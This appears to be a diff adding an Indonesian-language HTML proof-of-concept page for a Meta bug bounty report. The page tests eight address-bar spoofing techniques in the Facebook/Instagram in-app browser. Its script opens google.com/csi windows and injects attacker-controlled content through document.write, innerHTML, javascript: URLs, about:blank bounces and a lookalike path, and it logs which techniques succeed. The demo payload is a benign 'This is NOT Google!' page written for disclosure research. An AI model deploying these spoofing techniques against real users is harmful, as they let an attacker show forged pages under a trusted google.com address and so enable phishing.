@@ -1,0 +1,411 @@
+
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark">
+<title>PoC /csi — Teknik Alternatif Address Bar Spoofing</title>
+<!--
+  AUTHORIZED RESEARCH PoC
+  Konteks : Meta Bug Bounty, laporan #1028403566843320 (follow-up incomplete fix #699975203019493)
+  Strategi: Bar kini hanya menampilkan URL yang COMMIT (pending/stop/gagal tidak lagi
+            ditampilkan). Satu-satunya cara mendapat google.com di bar: navigasi NYATA
+            ke https://www.google.com/csi (respons 204/telemetri, cepat commit).
+            Pertarungan pindah ke sisi KONTEN:
+            - T1  204-paint persistence : konten ditulis dulu, /csi commit (bar OK),
+                  dokumen kosong 204 kadang mempertahankan paint lama
+            - T2/T5 matriks API (write / open+write / writeln / innerHTML / appendChild /
+                  insertAdjacentHTML) pada jendela committed & pra-commit
+            - T3  injeksi lewat javascript: URL
+            - T4  bounce about:blank setelah commit (uji pewarisan origin)
+            - T6  diagnostik timeline origin /csi
+            - T7  innerHTML + assign-hammer /csi
+            - T8  lookalike path /www.google.com/csi (tanpa trik origin sama sekali)
+  Batasan : payload HANYA halaman demo "This is NOT Google!" — tanpa form kredensial,
+            tanpa exfiltration, tanpa penargetan pengguna nyata.
+-->
+<style>
+:root{--bg:#0f1115;--panel:#171b23;--line:#2a3040;--txt:#e8eaf0;--dim:#9aa3b2;--ok:#3ddc84;--err:#ff5c69;--warn:#ffb84d;--info:#6ab7ff;--acc:#9b7dff}
+*{box-sizing:border-box}
+html,body{margin:0}
+body{background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,sans-serif;font-size:clamp(14px,2.7vw,16px);line-height:1.55;padding:0 0 40px}
+.wrap{max-width:720px;margin:0 auto;padding:clamp(12px,3.5vw,24px)}
+.banner{background:#2b1d02;border:1px solid #8a6a1c;color:#ffd479;border-radius:10px;padding:10px 14px;font-size:clamp(12px,2.6vw,13.5px);margin-bottom:16px}
+h1{font-size:clamp(18px,4.6vw,26px);margin:0 0 6px}
+h2{font-size:clamp(15px,3.6vw,19px);margin:24px 0 8px;color:var(--acc)}
+h2:first-of-type{margin-top:14px}
+.sub{color:var(--dim);font-size:clamp(12px,2.8vw,14px);margin:0 0 8px}
+ol{padding-left:20px;margin:6px 0;color:var(--dim);font-size:clamp(12px,2.8vw,14px)}
+.legend{border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:10px 0 4px;color:var(--dim);font-size:clamp(11.5px,2.6vw,13.5px);display:grid;gap:6px}
+.btn{display:block;width:100%;text-align:left;background:var(--panel);color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:7px 0;font-size:clamp(13px,2.9vw,15px);cursor:pointer}
+.btn:active{background:#1f2533}
+.tag{display:inline-block;font-size:10.5px;letter-spacing:.4px;color:var(--acc);border:1px solid var(--acc);border-radius:6px;padding:0 6px;margin-right:8px;vertical-align:1px}
+.btn small{display:block;color:var(--dim);font-size:clamp(11px,2.5vw,12.5px);margin-top:2px}
+.row{display:flex;gap:8px}
+.row .btn{flex:1}
+#log{background:#0a0c10;border:1px solid var(--line);border-radius:10px;padding:10px 12px;max-height:46vh;overflow:auto;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:clamp(11px,2.5vw,13px);white-space:pre-wrap;word-break:break-word}
+.l-ok{color:var(--ok)}.l-err{color:var(--err)}.l-warn{color:var(--warn)}.l-info{color:var(--info)}.l-dim{color:var(--dim)}
+textarea{width:100%;background:#0a0c10;color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px;font-family:ui-monospace,monospace;font-size:12px;line-height:1.5}
+#notes{min-height:230px;margin:8px 0 4px}
+#copyout{min-height:140px;margin-top:10px;display:none}
+code{color:var(--info)}
+@media (max-width:640px){.row{flex-direction:column}}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="banner"><b>AUTHORIZED RESEARCH</b> — PoC untuk laporan Meta Bug Bounty #1028403566843320. Gunakan hanya untuk pengujian Anda sendiri; jangan diarahkan ke pengguna nyata.</div>
+  <h1>PoC /csi — Teknik Alternatif</h1>
+  <p class="sub">Bar kini hanya menampilkan URL yang commit. Jadi bar=google.com dicapai lewat navigasi <b>nyata</b> ke <code>google.com/csi</code> (204), lalu konten disuntik lewat API alternatif, javascript: URL, bounce origin, atau paint-persistence.</p>
+
+  <h2>Cara pakai</h2>
+  <ol>
+    <li>Upload <code>poc_csi.html</code> ke repo GitHub Pages; untuk T8 juga upload <code>csi-path-index.html</code> (ganti nama jadi <code>index.html</code>) di folder <code>spoof/www.google.com/csi/</code>.</li>
+    <li>Buka lewat in-app browser FB/IG, rekam layar sebelum tap.</li>
+    <li>Jalankan <b>T6 dulu</b> (diagnostik: berapa lama jendela /csi masih writable), lalu T5 → T2 → T1 → T3 → T4 → T7 → T8.</li>
+    <li><b>Definisi spoof berhasil: bar = google.com DAN konten = halaman PoC.</b> Setiap varian, catat keduanya.</li>
+    <li>Salin log + isi templat, kirim ke saya.</li>
+  </ol>
+
+  <h2>Cara membaca log</h2>
+  <div class="legend">
+    <div><span class="l-ok">API=OK pada jendela committed</span> — satu API lolos = spoof di bar google.com ASLI → temuan bypass baru.</div>
+    <div><span class="l-err">semua API SecurityError</span> — origin enforcement kini nyata di level API; catat untuk root cause.</div>
+    <div><span class="l-info">T6 SAME-ORIGIN sampai t=…ms</span> — ukuran jendela writable pra-commit; write instan harus di bawah angka itu.</div>
+    <div><span class="l-warn">javascript: / bounce diblokir</span> — jalur ditutup; tetap data penting untuk laporan.</div>
+  </div>
+
+  <h2>Varian uji</h2>
+  <div id="variants"></div>
+
+  <div class="row">
+    <button class="btn" id="b-stop">Stop semua interval</button>
+    <button class="btn" id="b-probe">Probe jendela terakhir</button>
+  </div>
+  <div class="row">
+    <button class="btn" id="b-copy">Salin log</button>
+    <button class="btn" id="b-clear">Bersihkan log</button>
+  </div>
+  <textarea id="copyout" readonly spellcheck="false"></textarea>
+
+  <h2>Templat catatan hasil (isi manual)</h2>
+  <textarea id="notes" spellcheck="false">
+LAPORAN #1028403566843320 - hasil uji teknik alternatif berbasis /csi
+App/versi : Facebook iOS [versi persis]
+Perangkat : [model] / iOS [versi persis]
+Tanggal uji :
+
+T6 diag timeline        : SAME-ORIGIN sampai ___ms / langsung CROSS-ORIGIN
+T5 API pra-commit (0ms) : write=___ open+write=___ writeln=___ innerHTML=___ append=___ insertAdj=___
+T2 API committed (1,2s) : write=___ open+write=___ writeln=___ innerHTML=___ append=___ insertAdj=___
+T1 204-paint            : bar=google.com? ___ | konten bertahan? ___
+T3 javascript: URL      : terkirim/diblokir | konten berubah? ___
+T4 bounce about:blank   : post-bounce SAME-ORIGIN? ___ | write=___
+T7 innerHTML + hammer   : bar=? | konten bertahan? ___
+T8 lookalike path       : bar menampilkan? ___ (tulis persis)
+
+Kesimpulan :
+</textarea>
+  <div class="row">
+    <button class="btn" id="b-notes">Salin templat terisi</button>
+    <button class="btn" id="b-reset">Kembalikan templat</button>
+  </div>
+
+  <h2>Log</h2>
+  <div id="log"></div>
+</div>
+
+<script>
+'use strict';
+
+function payloadHTML() {
+  return '<div style="text-align:center;font-family:Arial,Helvetica,sans-serif;background:#fff;color:#202124;min-height:100vh;padding-top:60px;">'
+    + '<img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_160x56dp.png" alt="Google" style="margin-bottom:24px" onerror="this.style.display=\'none\'">'
+    + '<h1 style="color:#d93025;font-size:28px;margin:8px 0;">This is NOT Google!</h1>'
+    + '<p style="margin:6px 16px;">Halaman ini BUKAN google.com — seluruh konten di bawah kendali attacker, tetapi address bar menampilkan google.com.</p>'
+    + '<p style="color:#5f6368;">PoC #1028403566843320 · ditulis: ' + new Date().toISOString() + '</p>'
+    + '</div>';
+}
+
+if (location.hash === '#payload') {
+  document.body.innerHTML = payloadHTML();
+  document.title = 'Google';
+} else {
+
+var t0 = Date.now();
+var logEl = document.getElementById('log');
+var logs = [];
+try { logs = JSON.parse(localStorage.getItem('poclog4') || '[]') || []; } catch (e) { logs = []; }
+
+function save() { try { localStorage.setItem('poclog4', JSON.stringify(logs.slice(-600))); } catch (e) {} }
+function stamp() { return '[+' + ((Date.now() - t0) / 1000).toFixed(1) + 's] '; }
+function render(line) {
+  var s = document.createElement('div');
+  s.className = 'l-' + (line.c || 'dim');
+  s.textContent = line.t + line.m;
+  logEl.appendChild(s);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function log(msg, cls) {
+  var line = { t: stamp(), m: msg, c: cls || 'dim' };
+  logs.push(line);
+  if (logs.length > 600) logs = logs.slice(-600);
+  save();
+  render(line);
+}
+
+var lastWin = null;
+var timers = [];
+
+function csiURL() { return 'https://www.google.com/csi?poc=' + Date.now(); }
+
+function openWin(url, label) {
+  var w = window.open(url);
+  if (w) lastWin = w;
+  else log(label + ' → window.open diblokir / null', 'err');
+  return w;
+}
+
+function tryWrite(win, label, quiet) {
+  try {
+    win.document.write(payloadHTML());
+    win.document.close();
+    if (!quiet) log(label + ' → document.write BERHASIL (cek bar + konten)', 'ok');
+    return true;
+  } catch (e) {
+    if (!quiet) log(label + ' → write GAGAL: ' + e.name + ' (' + e.message + ')', 'err');
+    return false;
+  }
+}
+
+function probe(win, label) {
+  if (!win) { log(label + ' → tidak ada referensi jendela', 'warn'); return; }
+  try {
+    var rs = win.document.readyState;
+    var href;
+    try { href = win.location.href; } catch (e2) { href = 'SEC_ERR(cross-origin)'; }
+    log(label + ' → readyState=' + rs + ' | location=' + href + ' | SAME-ORIGIN (bisa ditulis)', 'info');
+  } catch (e) {
+    log(label + ' → CROSS-ORIGIN (' + e.name + ') → write tidak mungkin', 'warn');
+  }
+}
+
+/* Matriks 6 API berbeda — patch mungkin hanya menambal document.write */
+function apiMatrix(w, tag) {
+  var payload = payloadHTML();
+  var r = [];
+  try { w.document.write(payload); w.document.close(); r.push('write=OK'); } catch (e) { r.push('write=' + e.name); }
+  try { w.document.open(); w.document.write(payload); w.document.close(); r.push('open+write=OK'); } catch (e) { r.push('open+write=' + e.name); }
+  try { w.document.writeln(payload); r.push('writeln=OK'); } catch (e) { r.push('writeln=' + e.name); }
+  try { w.document.documentElement.innerHTML = payload; r.push('innerHTML=OK'); } catch (e) { r.push('innerHTML=' + e.name); }
+  try { w.document.body.appendChild(w.document.createElement('div')); r.push('appendChild=OK'); } catch (e) { r.push('appendChild=' + e.name); }
+  try { w.document.body.insertAdjacentHTML('beforeend', payload); r.push('insertAdj=OK'); } catch (e) { r.push('insertAdj=' + e.name); }
+  log(tag + ' → ' + r.join(' | '), 'info');
+}
+
+/* T1 — 204-paint persistence: konten dulu, lalu /csi commit (bar OK) */
+function t1() {
+  log('T1: about:blank → write → replace(' + csiURL() + ') — uji paint bertahan saat commit 204', 'info');
+  var w = openWin('about:blank', 'T1');
+  if (!w) return;
+  tryWrite(w, 'T1 (about:blank)');
+  setTimeout(function () {
+    try {
+      w.location.replace(csiURL());
+      log('T1 → navigasi /csi dikirim. AMATI VISUAL: bar google.com? konten PoC bertahan? (204 kosong kadang tidak menimpa paint lama)', 'info');
+    } catch (e) { log('T1 → replace gagal: ' + e.name, 'err'); }
+  }, 300);
+  setTimeout(function () { probe(w, 'T1 t=1,5s'); }, 1500);
+  setTimeout(function () { probe(w, 'T1 t=4s'); }, 4000);
+}
+
+/* T2 — matriks API pada jendela yang sudah commit (bar = google.com asli) */
+function t2() {
+  log('T2: buka /csi → tunggu commit 1,2s → matriks API di jendela committed', 'info');
+  var w = openWin(csiURL(), 'T2');
+  if (!w) return;
+  setTimeout(function () {
+    probe(w, 'T2 pre-matrix');
+    apiMatrix(w, 'T2 (committed)');
+  }, 1200);
+}
+
+/* T3 — injeksi lewat javascript: URL ke jendela committed */
+function t3() {
+  log('T3: buka /csi → commit → win.location = javascript:…', 'info');
+  var w = openWin(csiURL(), 'T3');
+  if (!w) return;
+  setTimeout(function () {
+    var js = 'javascript:void((function(){document.documentElement.innerHTML=' + encodeURIComponent(JSON.stringify(payloadHTML())) + '})())';
+    try {
+      w.location.href = js;
+      log('T3 → javascript: URL terkirim — cek visual (normalnya diblokir diam-diam lintas origin)', 'info');
+    } catch (e) { log('T3 → javascript: diblokir: ' + e.name, 'err'); }
+    setTimeout(function () { probe(w, 'T3 post-inject'); }, 400);
+  }, 1200);
+}
+
+/* T4 — bounce about:blank setelah commit: dari siapa about:blank mewarisi origin? */
+function t4() {
+  log('T4: buka /csi → commit → bounce ke about:blank → uji pewarisan origin + write', 'info');
+  var w = openWin(csiURL(), 'T4');
+  if (!w) return;
+  setTimeout(function () {
+    try {
+      w.location.assign('about:blank');
+      log('T4 → bounce ke about:blank terkirim', 'info');
+    } catch (e) { log('T4 → assign about:blank gagal: ' + e.name, 'err'); return; }
+    setTimeout(function () {
+      probe(w, 'T4 post-bounce');
+      if (tryWrite(w, 'T4 (write post-bounce)')) log('T4 → about:blank mewarisi OPENER origin → write legal (celah)', 'ok');
+    }, 400);
+  }, 1200);
+}
+
+/* T5 — matriks API INSTAN (pra-commit, 0ms + 100ms) */
+function t5() {
+  log('T5: buka /csi → matriks API instan pra-commit (0ms + 100ms)', 'info');
+  var w = openWin(csiURL(), 'T5');
+  if (!w) return;
+  apiMatrix(w, 'T5 (0ms)');
+  setTimeout(function () { apiMatrix(w, 'T5 (100ms)'); }, 100);
+  setTimeout(function () { probe(w, 'T5 probe 1s'); }, 1000);
+}
+
+/* T6 — diagnostik: berapa lama jendela /csi masih writable? */
+function t6() {
+  log('T6 DIAG: buka /csi → sampling origin tiap 100ms (3 detik)', 'info');
+  var w = openWin(csiURL(), 'T6');
+  if (!w) return;
+  var n = 0;
+  var id = setInterval(function () {
+    n++;
+    try {
+      var rs = w.document.readyState;
+      if (n === 1 || n % 5 === 0) log('T6 t=' + (n * 100) + 'ms → SAME-ORIGIN readyState=' + rs, 'info');
+      if (n >= 30) { clearInterval(id); log('T6: tetap SAME-ORIGIN lebih dari 3s (commit lambat / 204 tidak mengganti dokumen) → write legal lama', 'ok'); }
+    } catch (e) {
+      clearInterval(id);
+      log('T6 → CROSS-ORIGIN pada t=' + (n * 100) + 'ms → jendela writable /csi berakhir di situ; write instan harus lebih cepat dari angka ini', 'warn');
+    }
+  }, 100);
+  timers.push(id);
+}
+
+/* T7 — innerHTML + assign-hammer /csi (API alternatif + keep-alive) */
+function t7() {
+  log('T7: about:blank → innerHTML payload → assign-hammer /csi tiap 10ms', 'info');
+  var w = openWin('about:blank', 'T7');
+  if (!w) return;
+  try {
+    w.document.documentElement.innerHTML = payloadHTML();
+    log('T7 → innerHTML pada about:blank BERHASIL', 'ok');
+  } catch (e) {
+    log('T7 → innerHTML gagal: ' + e.name + ' — fallback document.write', 'warn');
+    tryWrite(w, 'T7 (fallback)');
+  }
+  var id = setInterval(function () {
+    try { w.location.assign(csiURL()); } catch (e) {}
+    try { w.document.documentElement.innerHTML = payloadHTML(); } catch (e) {}
+  }, 10);
+  timers.push(id);
+  log('T7 → hammer aktif — amati bar dan konten', 'info');
+}
+
+/* T8 — lookalike path (tanpa trik origin): /spoof/www.google.com/csi/ */
+function t8() {
+  var base = location.pathname.replace(/[^/]*$/, '');
+  var url = 'https://' + location.host + base + 'www.google.com/csi/';
+  log('T8: lookalike path → ' + url, 'info');
+  log('T8 → pastikan csi-path-index.html sudah diupload sebagai index.html di folder spoof/www.google.com/csi/', 'warn');
+  var w = window.open(url);
+  if (w) lastWin = w;
+  log('T8 → cek bar: sebagian bar in-app memotong tampilan sehingga google.com/csi paling menonjol — murni isu display, tanpa origin', 'info');
+}
+
+var VARIANTS = [
+  { tag: 'DIAG', title: 'T6 — Timeline origin /csi (jalankan dulu)', desc: 'Berapa lama jendela /csi masih writable sebelum commit? Acuan untuk semua varian lain.', fn: function(){ t6(); } },
+  { tag: 'API', title: 'T5 — Matriks 6 API instan (pra-commit)', desc: 'write / open+write / writeln / innerHTML / appendChild / insertAdjacentHTML pada 0ms & 100ms. Patch mungkin hanya menambal document.write.', fn: function(){ t5(); } },
+  { tag: 'API', title: 'T2 — Matriks API pada jendela committed', desc: 'Bar sudah google.com ASLI (commit nyata /csi). Kalau satu API lolos = spoof penuh.', fn: function(){ t2(); } },
+  { tag: 'PAINT', title: 'T1 — 204-paint persistence', desc: 'Konten ditulis di about:blank, lalu /csi commit. Dokumen 204 kadang tidak menimpa paint lama → bar google.com + konten kita.', fn: function(){ t1(); } },
+  { tag: 'JSURL', title: 'T3 — Injeksi lewat javascript: URL', desc: 'win.location = javascript:… pada jendela committed. Normalnya diblokir; in-app browser lemah bisa lolos.', fn: function(){ t3(); } },
+  { tag: 'BOUNCE', title: 'T4 — Bounce about:blank setelah commit', desc: 'Dari siapa about:blank mewarisi origin? Kalau dari opener → write legal kembali.', fn: function(){ t4(); } },
+  { tag: 'API', title: 'T7 — innerHTML + assign-hammer /csi', desc: 'API alternatif + keep-alive 10ms pada /csi.', fn: function(){ t7(); } },
+  { tag: 'PATH', title: 'T8 — Lookalike path /www.google.com/csi', desc: 'Tanpa trik origin: URL di host Anda dengan path yang membaca www.google.com/csi. Uji apakah bar memotong tampilan.', fn: function(){ t8(); } }
+];
+
+var box = document.getElementById('variants');
+VARIANTS.forEach(function (v) {
+  var b = document.createElement('button');
+  b.className = 'btn';
+  b.innerHTML = '<span class="tag">' + v.tag + '</span>' + v.title + (v.desc ? '<small>' + v.desc + '</small>' : '');
+  b.addEventListener('click', function () {
+    try { v.fn(); } catch (e) { log(v.tag + ' → error: ' + e.name + ' (' + e.message + ')', 'err'); }
+  });
+  box.appendChild(b);
+});
+
+document.getElementById('b-stop').addEventListener('click', function () {
+  var n = timers.length;
+  timers.forEach(function (id) { clearInterval(id); });
+  timers.length = 0;
+  log('Semua interval dihentikan (' + n + ')', 'info');
+});
+
+document.getElementById('b-probe').addEventListener('click', function () {
+  probe(lastWin, 'PROBE jendela terakhir');
+});
+
+document.getElementById('b-copy').addEventListener('click', function () {
+  var txt = logs.map(function (l) { return l.t + l.m; }).join('\n');
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block';
+  ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(
+      function () { log('Log tersalin ke clipboard', 'ok'); },
+      function () { log('Clipboard diblokir — salin manual dari kotak di bawah', 'warn'); }
+    );
+  } else {
+    log('Clipboard API tidak tersedia — salin manual dari kotak di bawah', 'warn');
+  }
+});
+
+document.getElementById('b-clear').addEventListener('click', function () {
+  logs = [];
+  save();
+  logEl.innerHTML = '';
+  log('Log dibersihkan', 'info');
+});
+
+var NOTES_DEFAULT = document.getElementById('notes').value;
+document.getElementById('b-notes').addEventListener('click', function () {
+  var txt = document.getElementById('notes').value;
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block';
+  ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(
+      function () { log('Templat tersalin ke clipboard', 'ok'); },
+      function () { log('Clipboard diblokir — salin manual dari kotak di bawah', 'warn'); }
+    );
+  } else {
+    log('Clipboard API tidak tersedia — salin manual dari kotak di bawah', 'warn');
+  }
+});
+document.getElementById('b-reset').addEventListener('click', function () {
+  document.getElementById('notes').value = NOTES_DEFAULT;
+  log('Templat dikembalikan ke awal', 'info');
+});
+
+logs.forEach(render);
+log('PoC /csi alternatif dibuka · ' + new Date().toISOString(), 'info');
+log('UA: ' + navigator.userAgent, 'dim');
+log('Logika: bar kini commit-only → bar=google.com dicapai lewat commit NYATA ke /csi; pertarungan pindah ke sisi KONTEN (API alternatif, javascript:, bounce, paint).', 'info');
+log('Jalankan T6 dulu untuk mengetahui jendela writable /csi di versi app ini.', 'warn');
+
+}
+</script>
+</body>
+</html>
